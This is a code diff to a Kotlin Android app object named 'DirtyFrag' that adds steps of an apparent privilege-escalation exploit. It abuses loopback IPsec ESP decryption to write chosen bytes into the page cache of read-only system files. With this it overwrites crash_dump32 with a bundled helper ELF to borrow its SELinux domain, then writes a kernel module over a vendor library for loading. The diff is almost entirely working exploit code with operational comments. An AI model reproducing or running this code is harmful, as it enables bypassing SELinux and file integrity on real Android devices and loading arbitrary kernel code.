@@ -318,7 +318,7 @@ object DirtyFrag {
             Log.i(TAG, line)
             // A wrong patch kills init and panics the kernel within milliseconds,
             // taking logcat with it.  Persist the verdict first.
-            runCatching { File(f.parentFile, "dfhook.log").writeText(line + "\n") }
+            persist(ctx, line)
             return line
         } catch (t: Throwable) {
             val line = "df-$tag failed: ${t.javaClass.simpleName}: ${t.message}"
@@ -328,6 +328,222 @@ object DirtyFrag {
             runCatching { transform?.close() }
             runCatching { spiObj?.close() }
             runCatching { encap?.close() }
+        }
+    }
+
+    // ---- steps 2 and 3: the crash_dump bridge ------------------------------
+    //
+    // Everything above writes into a file this process can open itself.  A
+    // vendor_file is different: untrusted_app is denied on it, so the page that
+    // has to end up in the socket cannot be produced by us.  Upstream writes a
+    // small static ELF ("splicehelper") to offset 0 of crash_dump32; the file
+    // keeps its crash_dump_exec label, so exec'ing it transitions into the
+    // crash_dump domain, which *is* allowed to open vendor_file.
+    //
+    // The helper is aarch64, ET_EXEC, no PT_INTERP.  It is loaded by the kernel
+    // directly -- no linker64 involved -- which is why it does not have to be
+    // rebuilt for this 32-bit userspace.
+    private const val CRASH_DUMP = "/apex/com.android.runtime/bin/crash_dump32"
+    private const val HELPER_ASSET = "splicehelper"
+
+    // Candidates for the vendor_file the module gets written into.  Order is
+    // "least likely to be mapped by anything on this watch" first: the camera
+    // service does not exist on dace, and libbinderdebug is a debug helper.
+    // Everything here is vendor_file-labelled, so module_load accepts it, and
+    // pickCarrier() filters by "large enough", measured through the bridge.
+    private val CARRIERS = listOf(
+        "/vendor/lib/libbinderdebug.so",
+        "/vendor/lib/android.frameworks.cameraservice.device@2.1.so",
+        "/vendor/lib/android.frameworks.cameraservice.service@2.2.so",
+        "/vendor/lib/android.frameworks.sensorservice@1.0.so",
+        "/vendor/lib/android.hardware.audio.common@7.1-util.so",
+    )
+    private const val KO_ASSET = "dfr0.ko"
+
+    private external fun nativeReadViaHelper(
+        helper: String, target: String, offset: Int
+    ): ByteArray?
+
+    private external fun nativeSendEspViaHelper(
+        encapPort: Int, spi: Int, senderPort: Int,
+        helper: String, target: String, offset: Int, seq: Int, iv: ByteArray,
+    ): Int
+
+    /** IpSec transform + the AES block operation, reused across a batch. */
+    private class Esp(ctx: Context) {
+        private val ipsec = ctx.getSystemService(Context.IPSEC_SERVICE) as IpSecManager
+        private val encap: IpSecManager.UdpEncapsulationSocket
+        private val spiObj: IpSecManager.SecurityParameterIndex
+        private val transform: IpSecTransform
+        private val senderPort: Int
+        private val aes: Cipher
+        private var seq = 500
+
+        init {
+            val loopback = InetAddress.getByName("127.0.0.1")
+            encap = ipsec.openUdpEncapsulationSocket()
+            spiObj = ipsec.allocateSecurityParameterIndex(loopback)
+            val key = ByteArray(32).also { SecureRandom().nextBytes(it) }
+            senderPort = DatagramSocket(0).use { it.localPort }
+            transform = IpSecTransform.Builder(ctx)
+                .setEncryption(IpSecAlgorithm(IpSecAlgorithm.CRYPT_AES_CBC, key))
+                .setIpv4Encapsulation(encap, senderPort)
+                .buildTransportModeTransform(loopback, spiObj)
+            aes = Cipher.getInstance("AES/ECB/NoPadding")
+            aes.init(Cipher.DECRYPT_MODE, SecretKeySpec(key, "AES"))
+        }
+
+        fun iv(old: ByteArray, want: ByteArray): ByteArray {
+            val d = aes.doFinal(old)
+            return ByteArray(16) { (d[it].toInt() xor want[it].toInt()).toByte() }
+        }
+
+        fun send(path: String, off: Int, iv: ByteArray): Int =
+            nativeSendEsp(encap.port, spiObj.spi, senderPort, path, off, seq++, iv)
+
+        fun sendVia(helper: String, path: String, off: Int, iv: ByteArray): Int =
+            nativeSendEspViaHelper(encap.port, spiObj.spi, senderPort, helper, path, off, seq++, iv)
+
+        fun close() {
+            runCatching { transform.close() }
+            runCatching { spiObj.close() }
+            runCatching { encap.close() }
+        }
+    }
+
+    /**
+     * Step 2: put the helper at offset 0 of crash_dump32.
+     *
+     * The whole file does not have to be replaced -- an ELF header at offset 0
+     * is enough for the kernel to load *that* program, and the tail of the
+     * original file is never addressed by the new headers.
+     *
+     * Reversible by reboot: this is a page-cache edit, nothing on disk changes.
+     */
+    fun bridgeInstall(ctx: Context): String {
+        val blob = runCatching { ctx.assets.open(HELPER_ASSET).use { it.readBytes() } }
+            .getOrElse { return "df-bridge: asset $HELPER_ASSET: $it" }
+        if (blob.size < 64) return "df-bridge: helper asset is ${blob.size} bytes"
+
+        val f = File(CRASH_DUMP)
+        val pad = (16 - blob.size % 16) % 16
+        val oldTail = ByteArray(pad)
+        runCatching {
+            RandomAccessFile(f, "r").use { it.seek(blob.size.toLong()); it.readFully(oldTail) }
+        }.getOrElse { return "df-bridge: cannot read $CRASH_DUMP ($it)" }
+        val region = blob + oldTail
+
+        val esp = runCatching { Esp(ctx) }.getOrElse { return "df-bridge: ipsec: $it" }
+        try {
+            var i = 0
+            while (i < region.size) {
+                val want = region.copyOfRange(i, i + 16)
+                val old = ByteArray(16)
+                RandomAccessFile(f, "r").use { it.seek(i.toLong()); it.readFully(old) }
+                val rc = esp.send(CRASH_DUMP, i, esp.iv(old, want))
+                if (rc != 0) return "df-bridge: send at 0x${i.toString(16)} rc=$rc"
+                i += 16
+            }
+            Thread.sleep(250)
+            // Compare the whole region, not just the ELF magic: a datagram that
+            // silently failed mid-way would still leave a valid header.
+            val now = ByteArray(region.size)
+            RandomAccessFile(f, "r").use { it.seek(0); it.readFully(now) }
+            val line = "df-bridge: helper ${blob.size} B written, all_ok=" +
+                now.contentEquals(region) + " magic=${hex(now.copyOfRange(0, 4))}"
+            Log.i(TAG, line)
+            persist(ctx, line)
+            return line
+        } finally {
+            esp.close()
+        }
+    }
+
+    /**
+     * Steps 2+3 dry run: ask the patched crash_dump32 to read 16 bytes of a
+     * vendor_file.  Bytes coming back means the exec worked, the domain
+     * transition happened, and crash_dump can open vendor_file -- i.e. the only
+     * thing left for step 3 is to call the same thing with a write.
+     */
+    fun bridgeRead(ctx: Context): String {
+        val need = koBytes(ctx)?.size ?: return "df-bridge-read: cannot read $KO_ASSET"
+        val sb = StringBuilder("df-bridge-read:")
+        var any = false
+        for (p in CARRIERS) {
+            val head = nativeReadViaHelper(CRASH_DUMP, p, 0)
+            val tail = nativeReadViaHelper(CRASH_DUMP, p, need - 16)
+            if (head != null) any = true
+            sb.append(' ').append(p.substringAfterLast('/'))
+                .append(":head=").append(if (head == null) "no" else hex(head.copyOfRange(0, 2)))
+                .append(",tail=").append(if (tail == null) "no" else "ok")
+        }
+        val line = if (any) sb.toString()
+                   else "df-bridge-read: FAILED on every carrier -- see logcat for helper exit codes"
+        Log.i(TAG, line)
+        persist(ctx, line)
+        return line
+    }
+
+    /** The first carrier that is at least as large as the module, measured
+     *  through the bridge (the only domain that can see vendor_file). */
+    private fun pickCarrier(need: Int): String? =
+        CARRIERS.firstOrNull { nativeReadViaHelper(CRASH_DUMP, it, need - 16) != null }
+
+    private fun koBytes(ctx: Context): ByteArray? =
+        runCatching { ctx.assets.open(KO_ASSET).use { it.readBytes() } }.getOrNull()
+
+    /**
+     * Step 3: replace the first bytes of the vendor_file carrier with the module.
+     *
+     * Two things here are not free:
+     *  - the IV needs the file's *current* content, and we cannot read it, so
+     *    every 16-byte block costs one exec of the helper in read mode;
+     *  - the carrier has to be at least as large as the module, otherwise the
+     *    tail is past EOF and silently never becomes page cache.  That is checked
+     *    first (one read at size-16) rather than discovered later as
+     *    "insmod: invalid module format".
+     */
+    fun bridgeWriteCarrier(ctx: Context): String {
+        val blob = koBytes(ctx) ?: return "df-ko: cannot read asset $KO_ASSET"
+        if (blob.size < 1024) return "df-ko: module asset is ${blob.size} bytes"
+        val pad = (16 - blob.size % 16) % 16
+        val region = blob + ByteArray(pad)
+
+        val carrier = pickCarrier(region.size)
+            ?: return "df-ko: no carrier is at least ${region.size} B"
+
+        val esp = runCatching { Esp(ctx) }.getOrElse { return "df-ko: ipsec: $it" }
+        try {
+            var i = 0
+            while (i < region.size) {
+                val want = region.copyOfRange(i, i + 16)
+                val old = nativeReadViaHelper(CRASH_DUMP, carrier, i)
+                    ?: return "df-ko: bridge read at 0x${i.toString(16)} failed (${i / 16} blocks in)"
+                val rc = esp.sendVia(CRASH_DUMP, carrier, i, esp.iv(old, want))
+                if (rc != 0) return "df-ko: send at 0x${i.toString(16)} rc=$rc"
+                i += 16
+            }
+            Thread.sleep(250)
+            val head = nativeReadViaHelper(CRASH_DUMP, carrier, 0)
+            val tail = nativeReadViaHelper(CRASH_DUMP, carrier, region.size - 16)
+            val line = "df-ko: ${blob.size} B -> $carrier, head_ok=" +
+                (head != null && head.contentEquals(region.copyOfRange(0, 16))) +
+                " tail_ok=" +
+                (tail != null && tail.contentEquals(region.copyOfRange(region.size - 16, region.size)))
+            Log.i(TAG, line)
+            persist(ctx, line)
+            return line
+        } finally {
+            esp.close()
+        }
+    }
+
+    /** The verdict has to survive a panic that takes logcat with it. */
+    private fun persist(ctx: Context, line: String) {
+        runCatching {
+            val de = ctx.createDeviceProtectedStorageContext()
+            de.filesDir.mkdirs()
+            File(de.filesDir, "dfhook.log").appendText(line + "\n")
         }
     }
 
